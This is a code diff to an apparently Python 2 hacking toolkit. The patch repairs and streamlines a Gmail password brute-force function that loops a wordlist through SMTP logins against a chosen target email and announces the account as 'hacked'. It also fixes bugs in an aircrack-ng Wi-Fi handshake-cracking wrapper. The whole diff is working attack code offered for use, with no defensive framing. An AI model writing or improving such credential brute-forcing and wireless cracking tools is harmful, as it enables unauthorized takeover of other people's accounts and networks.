@@ -1,4 +1,4 @@
-#!/usr/local/bin/python
+#!/usr/bin/env python2
 # coding: latin-1
 #if you use this code give me credit @tuf_unkn0wn
 #i do not give you permission to show / edit this script without my credit
@@ -21,9 +21,11 @@
 """
 import os
 import sys
+import time
 import random
 import socket
 import socks
+import smtplib
 import requests
 lred = '\033[91m'
 lblue = '\033[94m'
@@ -39,6 +41,10 @@ orange = '\033[33m'
 colorlist = [red, blue, green, yellow, lblue, purple, cyan, lred, lgreen, orange]
 randomcolor = random.choice(colorlist)
 banner3list = [red, blue, green, purple]
+R = lred
+G = lgreen
+B = lblue
+N = '\033[0m'
 def gmail():
 
   def main():
@@ -75,39 +81,36 @@ def gmail():
   main()
   print '\033[0m[1] start the attack'
   print '[2] exit'
-  option = input('==>')
-  if option == 1:
+  option = raw_input('==>')
+  if option.strip() == '1':
      file_path = raw_input('path of passwords file :')
   else:
-     system('clear')
+     os.system('clear')
      exit()
   pass_file = open(file_path,'r')
   pass_list = pass_file.readlines()
+  pass_file.close()
   def login():
       i = 0
       user_name = raw_input('target email :')
       server = smtplib.SMTP_SSL('smtp.gmail.com', 465)
       server.ehlo()
-      for password in pass_list:
+      for line in pass_list:
+        password = line.strip()
+        if not password:
+           continue
         i = i + 1
         print str(i) + '/' + str(len(pass_list))
         try:
            server.login(user_name, password)
-           system('clear')
-           main()
            print '\n'
            print '[+] This Account Has Been Hacked Password :' + password + '     ^_^'
-           break
-        except smtplib.SMTPAuthenticationError as e:
-           error = str(e)
-           if error[14] == '<':
-              system('clear')
-              main()
-              print '[+] this account has been hacked, password :' + password + '     ^_^'
-
-              break
-           else:
-              print '[!] password not found => ' + password
+           server.close()
+           return True
+        except smtplib.SMTPAuthenticationError:
+           print '[!] password not found => ' + password
+      server.close()
+      return False
   login()
 
 def insta():
@@ -336,10 +339,10 @@ def aircrack():
 	h = raw_input(G+"\033[1mHandshake file: \033[0m")
 	os.system("iwconfig")
 	i = raw_input(G+"\033[1mInterface: \033[0m")
-	os.system("airmon-ng start" + i)
-	a = 'aircrack-ng -b {0} -e {1} -w {2} {3} {4}'
+	os.system("airmon-ng start " + i)
+	a = 'aircrack-ng -b {0} -e {1} -w {2} {3}'.format(b, e, w, h)
 	os.system(a)
-	os.system("airmon-ng stop" + i)
+	os.system("airmon-ng stop " + i)
 
 def reaver():
 	os.system("iwconfig")
